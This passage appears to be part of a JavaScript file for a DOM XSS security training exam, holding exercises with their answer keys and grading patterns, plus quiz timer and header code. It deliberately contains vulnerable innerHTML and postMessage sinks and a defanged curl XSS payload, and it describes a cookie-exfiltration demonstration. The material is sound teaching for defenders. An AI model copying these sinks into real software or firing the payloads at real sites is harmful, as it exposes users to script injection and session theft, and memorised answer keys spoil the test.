(rows.js)", "kind": "code", "content": "const term = new URLSearchParams(location.search).get(\"q\");\nconst tr = document.createElement(\"tr\");\ntr.dataset.filter = term;\nconst td = document.createElement(\"td\");\ntd.textContent = term;\ntr.appendChild(td); tbody.appendChild(tr);"}, {"label": "ARTEFACT 2 \u2014 component B (rows-fast.js)", "kind": "code", "content": "const term = new URLSearchParams(location.search).get(\"q\");\ntbody.innerHTML = '<tr data-filter=\"' + term + '\"><td>' + term + '<\/td><\/tr>';"}]}, "question": "First click the exploitable line, then pick the correct reason.", "hint": "Both components touch the same data. The difference is which one hands the string to an HTML parser.", "explain": {"why": "Component B line 2 is the sink: string concatenation puts the term into an HTML string that innerHTML parses, so a crafted term can leave the attribute and inject markup. Component A builds nodes with APIs, so the same value stays inert; dataset attributes never execute.", "study": "'Optimised' string templates reintroduce the parser that DOM APIs avoided. Audit every template-literal-to-innerHTML path."}, "widget": {"phases": [{"type": "lines", "prompt": "STEP 1 \u2014 click the exploitable line.", "code": ["const term = new URLSearchParams(location.search).get(\"q\");", "const tr = document.createElement(\"tr\");", "tr.dataset.filter = term;", "const td = document.createElement(\"td\");", "td.textContent = term;", "tr.appendChild(td); tbody.appendChild(tr);", "tbody.innerHTML = '<tr data-filter=\"' + term + '\"><td>' + term + '<\/td><\/tr>';"], "correctLines": [6], "whyLines": ["Line 1 is the shared source.", "Lines 2-6 build nodes with APIs: no parsing of the term.", "Line 7 concatenates the term into an HTML string handed to the parser."]}, {"type": "choice", "prompt": "STEP 2 \u2014 why is that line exploitable while the other component is not?", "options": [{"t": "The concatenated string is parsed as HTML, so a crafted term can break out and inject markup", "correct": true, "why": "Right: the parser, not the data, is the difference."}, {"t": "The term is too long for an attribute", "correct": false, "why": "Length is irrelevant; the parsing context is the issue."}, {"t": "dataset attributes execute their values", "correct": false, "why": "data-* attributes are inert; component A is safe."}, {"t": "QA tested the wrong browser", "correct": false, "why": "Both behave the same in benign tests; only crafted values diverge."}]}], "kind": "steps"}}, {"id": "H04", "theme": "Prevention & Secure Coding", "kind": "qcm", "multi": false, "title": "Pick the CSP that actually closes it", "scenario": {"summary": "A CSP proposal versus a JSONP bypass on the same origin", "prose": "After a DOM XSS finding the team proposes: script-src 'self' cdn[.]example. The site works. But cdn[.]example also hosts a legacy JSONP endpoint that wraps any callback in script. An attacker who knows the domain can load that endpoint as a script source and run a chosen function, and the CSP above allows exactly that origin. The CISO asks which proposal actually closes the hole without breaking the CDN-hosted framework bundle."}, "question": "Which proposal actually closes the bypass?", "hint": "The obvious policy still allow-lists the origin that hosts the bypass. Think about what the policy must not trust.", "explain": {"why": "Retiring the JSONP endpoint and moving to nonce-based script-src with strict-dynamic closes it: no host allow-list remains that the attacker can reuse. Keeping cdn[.]example in script-src preserves the bypass, and report-only mode observes instead of blocking.", "study": "CSP bypasses usually come from allow-listed hosts with script-y endpoints. Audit every host you allow-list."}, "widget": {"options": [{"t": "Retire the JSONP endpoint; nonce + strict-dynamic script-src", "correct": true, "why": "Removes the bypass host and locks scripts to your own nonces."}, {"t": "Keep the script-src allow-list 'self' cdn[.]example as proposed", "correct": false, "why": "Sounds right, but it allow-lists the very origin hosting the JSONP bypass \u2014 the policy keeps the hole open."}, {"t": "Switch the same policy to report-only mode for a month", "correct": false, "why": "Monitoring is a first step, not a closure; the bypass keeps working."}, {"t": "Add 'unsafe-inline' alongside the nonce so it works", "correct": false, "why": "unsafe-inline reopens everything the policy was meant to block."}], "kind": "qcm"}}, {"id": "H05", "theme": "Response & Governance", "kind": "order", "multi": true, "title": "Rank the five findings by real risk", "scenario": {"summary": "Five client-side findings, one ranking, several traps", "prose": "", "artefacts": [{"label": "ARTEFACT 1 \u2014 bug-bounty intake (this week)", "kind": "prose", "content": "B1: DOM XSS via location.hash to innerHTML on the public marketing page.\nB2: DOM XSS in the admin console; requires an admin session on the internal domain.\nB3: Report 'unvalidated input in console.log' with a suggested CVSS of 9.8.\nB4: DOM XSS on /legacy/promo-2023, reachable, linked nowhere.\nB5: Self-XSS: the payload only runs if the victim pastes it into their own console."}]}, "question": "Rank the five findings from highest to lowest real risk.", "hint": "Reachability, impact and who must act decide the order. One report inflates its own score; one class needs victim cooperation.", "explain": {"why": "B1 tops the list: public, link-driven, weaponisable. B4 is public but unlinked, so lower reach. B2 is real but gated by admin access. B5 (self-XSS) needs the victim to attack themselves; it stays low unless chained. B3 is a false alarm: console.log is not a sink, and the 9.8 score is the reporter's inflation \u2014 the alarming text is the trap.", "study": "Risk = reachability x impact x likelihood of delivery. Challenge reporter-supplied CVSS scores."}, "widget": {"note": "Highest real risk first.", "items": [{"t": "B1 \u2014 public marketing page, hash to innerHTML"}, {"t": "B4 \u2014 legacy unlinked page, still reachable"}, {"t": "B2 \u2014 admin console behind admin session"}, {"t": "B5 \u2014 self-XSS, needs victim cooperation"}, {"t": "B3 \u2014 console.log finding with CVSS 9.8"}], "why": ["B1: public, weaponisable, money-adjacent pages.", "B4: public but with near-zero natural traffic.", "B2: genuine, but requires an admin session.", "B5: self-XSS alone needs the victim to attack themselves.", "B3: no sink, no execution; the CVSS is reporter-inflated."], "whyWrong": ["This belongs lower on the risk ladder.", "This belongs lower on the risk ladder.", "This belongs higher on the risk ladder.", "This belongs higher on the risk ladder.", "This belongs higher on the risk ladder."], "kind": "order"}}, {"id": "H06", "theme": "Response & Governance", "kind": "steps", "multi": true, "title": "Contain the widget with the least aggression", "scenario": {"summary": "Three-step response to confirmed client-side injection in a feedback widget", "prose": "Three users reported a 'Survey' overlay that was never deployed by marketing. Telemetry shows the overlay injected by the feedback widget after a fragment payload. The widget is served by a third party and configured through a URL fragment your page passes on. Legal is informed; the CISO wants containment now but no overreaction that harms the launch tomorrow.", "artefacts": [{"label": "ARTEFACT 1 \u2014 widget loader (snippet)", "kind": "code", "content": "const cfg = location.hash.slice(1);\nwidget.init(cfg);\n// inside widget.init:\npanel.innerHTML = cfg;"}, {"label": "ARTEFACT 2 \u2014 constraints", "kind": "prose", "content": "Launch campaign starts tomorrow 09:00. Feature flag FEEDBACK_V2 can disable the widget per route. Quarterly release train is three weeks away."}]}, "question": "Answer the three containment steps.", "hint": "Correlate the artefacts first. Then choose the smallest action that stops the bleeding.", "explain": {"why": "First confirm the path: fragment config into innerHTML inside the vendor widget. Then contain with the feature flag, which disables the widget on affected routes without touching the launch. The durable fix is a vendor patch plus a sanitising wrapper, tracked for the next train \u2014 not a site-wide shutdown.", "study": "Containment ladder: feature flag, route-level disable, component removal, site shutdown \u2014 use the least aggressive step that stops the attack."}, "widget": {"phases": [{"type": "choice", "prompt": "STEP 1 OF 3 \u2014 what do you confirm first?", "options": [{"t": "The injection path: fragment config passed into the vendor widget's innerHTML", "correct": true, "why": "Confirming the path stops you from containing the wrong component."}, {"t": "Whether marketing approved the overlay", "correct": false, "why": "Approval does not explain a payload-bearing injection."}, {"t": "The vendor's support SLA", "correct": false, "why": "Useful later; it is not the first confirmation."}]}, {"type": "choice", "prompt": "STEP 2 OF 3 \u2014 least aggressive containment that works before the launch?", "options": [{"t": "Disable the widget on affected routes with FEEDBACK_V2", "correct": true, "why": "Stops the attack immediately, touches nothing else."}, {"t": "Take the whole site offline until patched", "correct": false, "why": "Destroys the launch for no added safety on unaffected routes."}, {"t": "Wait for the quarterly release train", "correct": false, "why": "Users stay exposed for three weeks."}]}, {"type": "choice", "prompt": "STEP 3 OF 3 \u2014 durable fix to schedule?", "options": [{"t": "Vendor patch for the sink plus a sanitising wrapper in your loader", "correct": true, "why": "Fixes root cause on both sides of the boundary."}, {"t": "Block the word alert at the WAF", "correct": false, "why": "Fragment payloads never reach the WAF."}, {"t": "Rotate every customer password", "correct": false, "why": "Costly and misdirected; the flaw is client-side rendering."}]}], "kind": "steps"}}, {"id": "H07", "theme": "Sources & Sinks", "kind": "qcm", "multi": false, "title": "postMessage: the fix with two halves", "scenario": {"summary": "A widget trusts every message and renders raw HTML", "prose": "A dashboard widget renders messages from any window: window.addEventListener('message', e => panel.innerHTML = e.data.html). Partners embed the dashboard in iframes. The security ticket proposes three options. Option 1: validate e.origin against the partner allow-list only. Option 2: sanitise the HTML only. Option 3: validate the origin allow-list and sanitise the HTML before any sink. Attack surface note: partner sites are less hardened than yours, and one partner was compromised last year."}, "question": "Which option is correct?", "hint": "Two independent doors lead to the sink; closing one leaves the other open.", "explain": {"why": "Both halves are needed. Origin validation stops strangers from posting; sanitisation stops a compromised or misbehaving allowed partner from injecting markup through the same door. Either half alone leaves a working attack path.", "study": "postMessage handlers need sender validation AND sink-side handling. Treat partner data as untrusted even after origin checks."}, "widget": {"options": [{"t": "Validate e.origin allow-list AND sanitise the HTML before the sink", "correct": true, "why": "Closes both doors: strangers and compromised partners."}, {"t": "Validate e.origin against the allow-list only, and trust it fully", "correct": false, "why": "Defensible if partners were fully trusted \u2014 but one was compromised, so the sink stays reachable."}, {"t": "Sanitise the HTML at the sink only, and accept any sender", "correct": false, "why": "Any origin may still post; unvalidated senders can spam and abuse the handler."}, {"t": "Reply with postMessage(..., '*') so every partner gets answers", "correct": false, "why": "A wildcard target replies to anyone watching; it also fixes nothing."}], "kind": "qcm"}}, {"id": "H08", "theme": "Attacks & Payloads", "kind": "terminal", "multi": true, "title": "Prove the fragment never reaches the server", "scenario": {"summary": "Authorised staging test: fetch the page as the victim would", "prose": "You are on an authorised engagement against the staging shop. The support page reads the URL fragment into innerHTML. Legal wants evidence in two parts: the page as the victim's browser receives it, and proof of what the staging server actually logs. You have one shell. Deliver the fetch yourself; the server log is captured separately.", "artefacts": [{"label": "ARTEFACT 1 \u2014 authorised target", "kind": "prose", "content": "Target: staging[.]shop[.]example, page path /support. Authorisation letter ENG-2026-041 covers this host."}]}, "question": "Fetch the page exactly as the victim would, payload riding in the fragment.", "hint": "You get the objective and the environment only. Think about which tool fetches URLs, and where the payload must sit so the server never sees it.", "explain": {"why": "curl fetching the page with the payload after # reproduces the victim experience; the fragment is stripped before the request, so the server log shows only GET /support. Using ? instead would send the payload \u2014 that tests reflected XSS and would appear in logs.", "study": "Fragment delivery is the DOM XSS signature. Reproduce it with curl and compare server logs to see the blindness yourself."}, "widget": {"prompt": "pentest@lab:~$", "envShort": "authorised test box", "env": "Bash. curl is installed. Target: staging[.]shop[.]example /support (authorised). The shell log and the server log are captured separately.", "output": "<!DOCTYPE html>\n<html> ... <div id=\"note\"><\/div>\n<script>\n  document.getElementById('note').innerHTML = location.hash.slice(1);\n<\/script>\n<!-- server access log for this request: GET /support \u2192 200 -->\n<!-- the fragment after # never left the browser -->", "simPartial": "curl: (3) URL rejected \u2014 or the payload reached the server. Check quoting and the fragment marker.", "canonical": "curl 'hxxps://staging[.]shop[.]example/support#<img src=x onerror=alert(1)>'", "parts": [{"label": "tool: curl", "m": "tool", "v": "curl", "why": "curl performs the fetch from the shell."}, {"label": "target: staging host and /support path", "m": "regex", "v": "staging\\[\\.\\]shop\\[\\.\\]example/support", "why": "The authorised host and page."}, {"label": "payload: an <img onerror> injection", "m": "pattern", "v": "onerror", "why": "The payload uses an event handler, not a script tag."}, {"label": "delivery: payload sits after the # fragment marker", "m": "regex", "v": "#", "why": "The fragment is what the server never sees.", "bad": {"m": "regex", "v": "\\?[^']*onerror|\\?\\S*onerror"}, "whyBad": "You put the payload in the query string: that is reflected-XSS testing, and it WOULD appear in the server log \u2014 the opposite of the evidence legal wants."}], "nearMiss": [{"re": "curl\\s+[^'\"]*#.*\\s", "flags": "", "warn": "The URL was not quoted, so the shell would split the payload at spaces and treat the < as redirection. Quote the whole URL."}, {"re": "^\\s*curl\\s+-[ivXxoOI]", "flags": "", "warn": "You fetched with different options; the goal was a plain victim-equivalent GET of the page."}], "destructive": [], "partsDoc": [{"k": "curl", "v": "performs the HTTP fetch (defanged display: in the lab the real scheme is used)"}, {"k": "'...#<img src=x onerror=alert(1)>'", "v": "the full URL in single quotes, so the shell never splits the payload; everything after # is the fragment"}, {"k": "fragment behaviour", "v": "the browser strips the fragment before sending, so the server logs only GET /support \u2014 your evidence of server-side blindness"}], "kind": "terminal"}}, {"id": "H09", "theme": "Attacks & Payloads", "kind": "match", "multi": true, "title": "Match each technique to its detection or control", "scenario": {"summary": "Five client-side techniques and what answers them", "prose": "", "artefacts": [{"label": "ARTEFACT 1 \u2014 briefing notes", "kind": "prose", "content": "Techniques seen this quarter: mXSS via re-parsing, DOM clobbering, wildcard postMessage handlers, prototype pollution reaching an HTML gadget, and client-side JavaScript execution mapped in ATT&CK."}]}, "question": "Match every technique with the control or detection that answers it.", "hint": "Each technique has one primary answer: test the parser, freeze the globals, validate the sender, lock the prototype, or name the technique.", "explain": {"why": "mXSS is caught by re-parse testing of sanitiser output; clobbering by freezing named properties and Trusted Types; wildcard postMessage by origin allow-lists; prototype pollution by freezing Object.prototype and auditing deep merges; client-side JS execution maps to ATT&CK T1059.007.", "study": "These four techniques evade naive fixes \u2014 learn the dedicated control for each."}, "widget": {"left": [{"t": "Mutation XSS (mXSS)"}, {"t": "DOM clobbering"}, {"t": "postMessage with wildcard targetOrigin"}, {"t": "Prototype pollution into an HTML gadget"}, {"t": "Hunting the technique in ATT&CK"}], "right": [{"t": "Re-parse the sanitised output and compare before trusting it", "why": "Re-parsing exposes mutation that only appears after innerHTML."}, {"t": "Trusted Types plus freezing window named properties", "why": "Stops named-property overrides from reaching sinks."}, {"t": "Strict e.origin allow-list plus schema validation", "why": "Sender validation is the core answer for message handlers."}, {"t": "Freeze Object.prototype and audit deep-merge utilities", "why": "Kills the pollution primitive at its root."}, {"t": "T1059.007 \u2014 JavaScript/JScript", "why": "The ATT&CK technique for client-side script execution."}], "kind": "match"}}, {"id": "H10", "theme": "Prevention & Secure Coding", "kind": "qcm", "multi": false, "title": "React biography rendering", "scenario": {"summary": "dangerouslySetInnerHTML with or without sanitisation, versus plain text", "prose": "A React team renders user biographies that must keep bold and line breaks. Four proposals: (1) dangerouslySetInnerHTML with the raw bio, because the API is 'designed for HTML'; (2) <div>{bio}<\/div>; (3) dangerouslySetInnerHTML with DOMPurify.sanitize(bio); (4) sanitise the bio when it is submitted, store it clean, then dangerouslySetInnerHTML on read. The QA lead notes stored payloads must also survive legacy mobile clients that render the same field."}, "question": "Which proposal is correct here?", "hint": "One option is the safe advice from easier tiers \u2014 but it drops the formatting. Two options trust the wrong moment.", "explain": {"why": "Sanitising at render time (option 3) protects every client that renders the field, including the legacy ones. Raw insertion trusts attacker text; plain text drops required formatting; sanitising only at submit time breaks whenever a new rendering context or legacy client appears \u2014 the stored string is one bug away from raw HTML again.", "study": "Sanitise at the sink, at render time, for the exact context. Escape hatches like dangerouslySetInnerHTML need a sanitiser every single time."}, "widget": {"options": [{"t": "dangerouslySetInnerHTML with DOMPurify.sanitize(bio)", "correct": true, "why": "Formatting kept, scripts stripped, protected at every render."}, {"t": "dangerouslySetInnerHTML with the raw biography string", "correct": false, "why": "Direct injection: the escape hatch with no sanitiser."}, {"t": "<div>{bio}<\/div> plain JSX child rendering", "correct": false, "why": "Safe but drops the bold and line breaks the product requires \u2014 right advice for plain text, wrong for this requirement."}, {"t": "Sanitise at submit time only, store it clean, render raw", "correct": false, "why": "Defensible for closed systems, but legacy clients render the same field and sanitising-on-input is fragile across contexts."}], "kind": "qcm"}}, {"id": "H11", "theme": "Response & Governance", "kind": "order", "multi": true, "title": "Order the incident response steps", "scenario": {"summary": "Client-side skimmer incident: five steps, one tempting shortcut", "prose": "A skimmer is confirmed on the checkout page, injected through a DOM XSS in the search box. The CISO wants order in the response. One step is tempting to pull forward: 'wipe and redeploy the frontend' \u2014 it feels decisive but destroys the evidence you need for the payment-brand notification.", "artefacts": [{"label": "ARTEFACT 1 \u2014 draft board", "kind": "prose", "content": "Steps as drafted (unordered):\n1. Wipe and redeploy the frontend immediately\n2. Confirm scope: which routes and widgets can host the injection\n3. Contain: disable the affected widget path\n4. Eradicate: fix the sink and remove the injected code\n5. Recover and monitor, then run lessons-learned"}]}, "question": "Order the correct response steps, dropping the tempting shortcut.", "hint": "The shortcut destroys evidence; the professional order runs confirm, contain, eradicate, recover.", "explain": {"why": "Confirm scope first, contain on evidence, eradicate the root cause, then recover and review. Wiping first destroys the artefacts the payment-brand notification requires, and never confirms the scope it claims to fix.", "study": "Follow the standard IR cycle (identify, contain, eradicate, recover, lessons). Decisive-looking destructive steps are rarely first."}, "widget": {"note": "First step at the top.", "items": [{"t": "Confirm scope: routes and widgets that can host the injection"}, {"t": "Contain: disable the affected widget path"}, {"t": "Eradicate: fix the sink, remove injected code"}, {"t": "Recover, monitor, then lessons-learned"}, {"t": "Wipe and redeploy the frontend immediately"}], "why": ["Scope first: you must know what is affected before touching anything.", "Containment stops ongoing harm without destroying evidence.", "Eradication removes the root cause once harm is stopped.", "Recovery and lessons close the incident properly.", "The wipe is the tempting shortcut: it destroys evidence and skips scope."], "whyWrong": ["Destructive shortcuts do not belong anywhere in a correct sequence.", "Destructive shortcuts do not belong anywhere in a correct sequence.", "Destructive shortcuts do not belong anywhere in a correct sequence.", "Destructive shortcuts do not belong anywhere in a correct sequence.", "Destructive shortcuts do not belong anywhere in a correct sequence."], "kind": "order"}}, {"id": "H12", "theme": "Sources & Sinks", "kind": "steps", "multi": true, "title": "Preview iframe: blue detects, red proves", "scenario": {"summary": "Same widget from both sides, one step each", "prose": "A preview iframe receives design changes from its parent window and renders them. The handler is: window.onmessage = e => preview.innerHTML = e.data.markup. No origin check exists. The blue shift watches production; the red team (authorised, same engagement) demonstrates the chain against the test tenant only.", "artefacts": [{"label": "ARTEFACT 1 \u2014 preview-frame.js", "kind": "code", "content": "window.onmessage = function (e) {\n  preview.innerHTML = e.data.markup;\n};"}]}, "question": "Answer the blue and the red step.", "hint": "Blue: which single observation proves the sink is live? Red: which contained demonstration shows real impact?", "explain": {"why": "Blue detects by watching the handler: a message with markup lands and innerHTML renders it \u2014 the sink is live with no sender check. Red proves impact by posting a crafted message to the test iframe that reads document.cookie of the test account and sends it to the engagement collector: contained, authorised, and shows real impact.", "study": "Detection and exploitation of postMessage sinks are two different skills \u2014 practise both sides of the same handler."}, "widget": {"phases": [{"type": "choice", "persp": "blue", "prompt": "BLUE VIEW \u2014 which observation confirms the flaw?", "options": [{"t": "A posted message with markup is rendered by innerHTML with no origin check", "correct": true, "why": "Sink live, sender unverified: the flaw is confirmed."}, {"t": "The iframe loads slowly at peak times", "correct": false, "why": "Performance noise, not a security signal."}, {"t": "The CSP report endpoint is empty", "correct": false, "why": "No CSP means no reports \u2014 silence is not evidence of safety."}]}, {"type": "choice", "persp": "red", "prompt": "RED VIEW \u2014 the contained proof of impact is...", "options": [{"t": "A crafted message that exfiltrates the test account's cookie to the engagement collector", "correct": true, "why": "Contained, authorised, and proves real impact."}, {"t": "Running the payload against production users to count victims", "correct": false, "why": "Never in scope; production users are off-limits."}, {"t": "Reporting the flaw without any demonstration", "correct": false, "why": "No proof, no prioritisation."}]}], "kind": "steps"}}, {"id": "H13", "theme": "Prevention & Secure Coding", "kind": "fill", "multi": true, "title": "Complete the CSP header", "scenario": {"summary": "Three blanks in the draft CSP header", "prose": "", "artefacts": [{"label": "ARTEFACT 1 \u2014 draft header (before rollout)", "kind": "prose", "content": "Content-Security-Policy: default-src 'self'; script-src '____-R4nd0m' '____'; object-src '____'; report-uri /csp-report"}]}, "question": "Fill the three blanks so the header uses a nonce, strict-dynamic, and blocks objects.", "hint": "Three tokens: the nonce mechanism, the modern script-loading mode, and the object-src value that denies everything.", "explain": {"why": "The header needs 'nonce-R4nd0m' for your own scripts, 'strict-dynamic' to let trusted scripts load helpers without host allow-lists, and object-src 'none' to block plugin content entirely.", "study": "A nonce plus strict-dynamic is the modern CSP script posture; test it in report-only first and check every legacy inline script."}, "widget": {"text": "Content-Security-Policy: default-src 'self'; script-src '{}-R4nd0m' '{}'; object-src '{}'; report-uri /csp-report", "blanks": ["nonce", "strict-dynamic", "none"], "bank": ["nonce", "strict-dynamic", "none", "unsafe-inline", "eval", "self"], "why": ["Blank 1: the nonce mechanism for your own scripts.", "Blank 2: strict-dynamic lets trusted scripts load helpers safely.", "Blank 3: object-src 'none' blocks plugin content."], "whyWrong": ["That token weakens or fails the header here.", "That token weakens or fails the header here.", "That token weakens or fails the header here."], "kind": "fill"}}, {"id": "H14", "theme": "DOM XSS Fundamentals", "kind": "qcm", "multi": false, "title": "Classify the stored payload correctly", "scenario": {"summary": "Server encodes correctly, client sink executes anyway", "prose": "A product name field was once filled with <img src=x onerror=...> by an attacker with catalogue access. The API returns it properly JSON-encoded, and the server renders nothing itself. The product-detail page's client script takes the name from the API response and assigns it with innerHTML. The server team claims: 'our output encoding is correct, so this is not our issue.'", "artefacts": [{"label": "ARTEFACT 1 \u2014 detail.js", "kind": "code", "content": "fetch('/api/product/41').then(r => r.json()).then(d => {\n  title.innerHTML = d.name;\n});"}]}, "question": "Which classification and fix statement is correct?", "hint": "The server answer is almost true. Ask which component actually parses the payload into HTML.", "explain": {"why": "This is second-order DOM XSS: the payload was stored earlier, the server delivers it safely as data, and the client sink executes it. The fix belongs at the client sink; the server's encoding is indeed fine but does not close this path.", "study": "Second-order flows: stored input, safe transport, dangerous client sink. The sink owner owns the fix."}, "widget": {"options": [{"t": "Second-order DOM XSS; fix the client sink", "correct": true, "why": "Stored data, safe server, client sink executes \u2014 sink owner fixes."}, {"t": "Stored XSS; the server must encode more", "correct": false, "why": "Defensible in server-rendered apps, but the server already encodes correctly here; nothing it adds reaches this sink."}, {"t": "Reflected XSS in the API", "correct": false, "why": "Nothing is reflected into a response body as HTML."}, {"t": "Not exploitable because responses are JSON", "correct": false, "why": "JSON transport is safe \u2014 and irrelevant once the client parses the value as HTML."}], "kind": "qcm"}}, {"id": "H15", "theme": "Detection & Testing", "kind": "terminal", "multi": true, "title": "Inventory every sink in the bundle", "scenario": {"summary": "Forensic copy: list all three sink classes with line numbers", "prose": "Legal wants an inventory of dangerous sink occurrences in the frontend bundle of the preserved build, with line numbers for the report. The bundle is minified: one line can hold thousands of characters, so line numbers matter more than ever.", "artefacts": [{"label": "ARTEFACT 1 \u2014 environment", "kind": "prose", "content": "Working copy: /tmp/preserv/site. Bundle: dist/app.min.js. Installed tools: rg (ripgrep) and grep. No network."}]}, "question": "Print every line that contains innerHTML, document.write or eval( with line numbers.", "hint": "One command, one pass, three sink names. The tool choice is yours; the flags are not decoration.", "explain": {"why": "rg -n \"innerHTML|document\\.write|eval\\(\" dist/app.min.js lists every matching line with numbers (grep -E works identically). Forgetting -E turns the pipe into a literal character; -l would print only the file name and destroy the line-number evidence.", "study": "Alternation search is the standard sink inventory. Practise until the flags are automatic."}, "widget": {"prompt": "analyst@forensics:~$", "envShort": "forensic workstation", "env": "Working copy /tmp/preserv/site, bundle dist/app.min.js (minified). Tools: rg and grep. No network.", "output": "dist/app.min.js:812: e.innerHTML=t.name\n...\ndist/app.min.js:2388: document.write(otp)\ndist/app.min.js:5901: var q=eval(cfg)\n... (14 matches shown, 3 sink classes)", "simPartial": "(the search ran, but the output is missing sinks or line numbers \u2014 press Check to compare)", "canonical": "rg -n \"innerHTML|document\\.write|eval\\(\" dist/app.min.js", "parts": [{"label": "search tool: rg, grep or egrep", "m": "regex", "v": "^(rg|egrep|grep)(\\s|$)", "flags": "", "why": "Either installed fast-search tool is accepted.", "bad": {"m": "notregex", "v": "^(rg|egrep|grep)(\\s|$)"}, "whyBad": "That is not one of the installed search tools."}, {"label": "line numbers flag: -n", "m": "flag", "v": "-n", "why": "Legal asked for line numbers.", "bad": {"m": "flag", "v": "-l"}, "whyBad": "-l prints only file names \u2014 no line numbers, so the inventory loses its evidence value."}, {"label": "pattern: all three sink classes", "m": "patternall", "v": ["innerhtml", "document.write", "eval"], "why": "The inventory must cover innerHTML, document.write and eval( in one pass."}, {"label": "alternation parsed as a regex (-E, rg, or escaped pipe)", "m": "or", "v": [{"m": "flag", "v": "-E"}, {"m": "tool", "v": "rg"}, {"m": "regex", "v": "\\\\\\|", "flags": ""}], "why": "The pipe must be a regex alternation, not a literal character.", "bad": {"m": "or", "v": [{"m": "regex", "v": "\"[^\"]*\\|", "flags": ""}, {"m": "regex", "v": "'[^']*\\|", "flags": ""}]}, "whyBad": "Your pattern uses a pipe alternation without -E and without escaped pipes, so plain grep searches for the literal text 'innerHTML|document.write' and finds nothing."}, {"label": "target: dist/app.min.js", "m": "target", "v": "dist/app.min.js", "why": "The bundle is the named artefact.", "bad": {"m": "regex", "v": "\\s(src|\\.)(/|\\s)", "flags": ""}, "whyBad": "You searched the source tree instead of the preserved bundle."}], "nearMiss": [{"re": "-c\\b", "flags": "", "warn": "-c prints a count per file; the report needs the actual lines with numbers."}], "partsDoc": [{"k": "rg (or grep -E)", "v": "the fast code search tool; both installed tools are accepted"}, {"k": "-n", "v": "prefix each match with its line number"}, {"k": "\"innerHTML|document\\.write|eval\\(\"", "v": "alternation pattern covering all three sink classes (with -E, or escaped pipes for plain grep)"}, {"k": "dist/app.min.js", "v": "the preserved bundle under forensic review"}], "kind": "terminal"}}, {"id": "H16", "theme": "Response & Governance", "kind": "order", "multi": true, "title": "Rank containment from least to most aggressive", "scenario": {"summary": "Four containment options for the confirmed checkout injection", "prose": "The checkout injection from the morning is confirmed. The CISO asks for the options ranked from least to most aggressive, so the response can escalate only as far as needed. Options: feature-flag the widget off on checkout routes; ship a sink hotfix during a small change window; restart the application servers; take the entire site offline.", "artefacts": [{"label": "ARTEFACT 1 \u2014 response options board", "kind": "prose", "content": "O1: feature-flag FEEDBACK_V2 off on checkout routes.\nO2: ship a sink hotfix in a small change window.\nO3: restart the application servers.\nO4: take the entire site offline."}]}, "question": "Rank the four options from least to most aggressive.", "hint": "Business impact is the measure: what stops working, for how many users, for how long.", "explain": {"why": "The feature flag touches only the affected widget (least aggressive); a hotfix touches code but only that component; a restart disturbs every user for minutes while fixing nothing; full downtime is the last resort. The least aggressive option that actually stops the attack is the correct first move.", "study": "Rank containment by blast radius and duration, and stop escalating once the attack is stopped."}, "widget": {"note": "Least aggressive first.", "items": [{"t": "O1 \u2014 feature-flag the widget off on checkout routes"}, {"t": "O2 \u2014 sink hotfix in a small change window"}, {"t": "O3 \u2014 restart the application servers"}, {"t": "O4 \u2014 take the entire site offline"}], "why": ["O1: stops the attack, touches only the affected widget.", "O2: fixes root cause with a small, contained change.", "O3: disturbs every user for minutes and fixes nothing.", "O4: maximum blast radius; reserved for uncontainable cases."], "whyWrong": ["This option is more aggressive than the one above it.", "This option is more aggressive than the one above it.", "This option is less aggressive than the one below it.", "This option is less aggressive than the one below it."], "kind": "order"}}]};
+var META = EXAM.meta;
+var PASS = META.passMark;
+var S = null;
+function freshState(){
+  return {
+    order:[], pos:0, answered:{}, skipped:[], cur:null, checked:false,
+    isRunning:false, isManuallyPaused:false, isAutoPausedAfterCheck:false,
+    remaining:META.timerSeconds, perEx:null, reported:false, attempt:1,
+    fromReview:false, returnTo:null,
+    username:(typeof pendingUsername==='string'&&pendingUsername)?pendingUsername:'', hintUsed:{}
+  };
+}
+
+/* ============================== timer ============================== */
+function timerCounting(){
+  return S.isRunning && !S.isManuallyPaused && !S.isAutoPausedAfterCheck;
+}
+function tick(){
+  if(timerCounting()){
+    S.remaining=Math.max(0,S.remaining-1);
+    if(S.perEx && S.perEx.active && !S.cur.checked){ S.perEx.remaining=Math.max(0,S.perEx.remaining-1);
+      if(S.perEx.remaining===0){ autoSkipTimedOut(); } }
+    if(S.remaining===0){ finishExam(); return; }
+  }
+  drawTimer();
+}
+function drawTimer(){
+  var t=$('#h-time'), m=$('#h-mode');
+  if(!t)return;
+  t.textContent=fmtSec(S.remaining);
+  if(S.isManuallyPaused && S.isAutoPausedAfterCheck){
+    m.textContent='\u23F8 paused by you \u00B7 review mode'; m.className='h-mode mode-mpause';
+  } else if(S.isManuallyPaused){
+    m.textContent='\u23F8 paused by you'; m.className='h-mode mode-mpause';
+  } else if(S.isAutoPausedAfterCheck){
+    m.textContent='\u23F8 Timer paused \u2014 review mode'; m.className='h-mode mode-apause';
+  } else if(S.isRunning){
+    m.textContent='\u25B6 running'; m.className='h-mode mode-run';
+  } else {
+    m.textContent='\u23F8 not started'; m.className='h-mode mode-mpause';
+  }
+  var px=$('#h-px'), pe=S.perEx;
+  if(px){
+    if(pe && pe.active && S.cur && S.cur.ex.id===pe.exId && !S.cur.checked){
+      px.classList.remove('hidden');
+      px.textContent='\u23F1 this exercise: '+fmtSec(pe.remaining);
+    } else { px.classList.add('hidden'); }
+  }
+}
+function startTimer(){ S.isRunning=true; S.isManuallyPaused=false; drawTimer(); }
+
+/* ============================== header ============================== */
+function buildHeader(){
+  var h=$('#hdr');
+  h.innerHTML=
+    '<div id="hdr-row">'+
+      '<span class="h-title">'+esc(META.title)+'</span>'+
+      '<span class="h-count" id="h-count"></span>'+
+      '<span class="badge badge-'+META.difficulty+'" id="h-badge">'+icon('shield')+esc(META.severityLabel)+'</span>'+
+      '<span class="h-timer"><span class="t-big" id="h-time">'+fmtSec(S.remaining)+'</span><span class="h-mode" id="h-mode"></span><span class="h-mode mode-mpause hidden" id="h-px"></span></span>'+
+      '<span class="h-score"><span class="t-big" id="h-score">0 / 0</span><span class="h-mode">live score</span></span>'+
+      '<span class="h-btns">'+
+        '<button class="hbtn hbtn-hint" id="b-hint">'+icon('hint')+' Hint (\u221210%)</button>'+
+        '<button class="hbtn hbtn-pause" id="b-pause">'+icon('pause')+' Pause</button>'+
+        '<button class="hbtn" id="b-revise">\u21A9 Revise</button>'+
+        '<button class="hbtn hbtn-skip" id="b-skip">Skip \u21E8</button>'+
+      '</span>'+
+    '</div>'+
+    '<div id="nav">'+
+      '<div class="progress"><i id="h-prog"></i></div>'+
+      '<div id="h-dots" role="navigation" aria-label="Exercise navigator"></div>'+
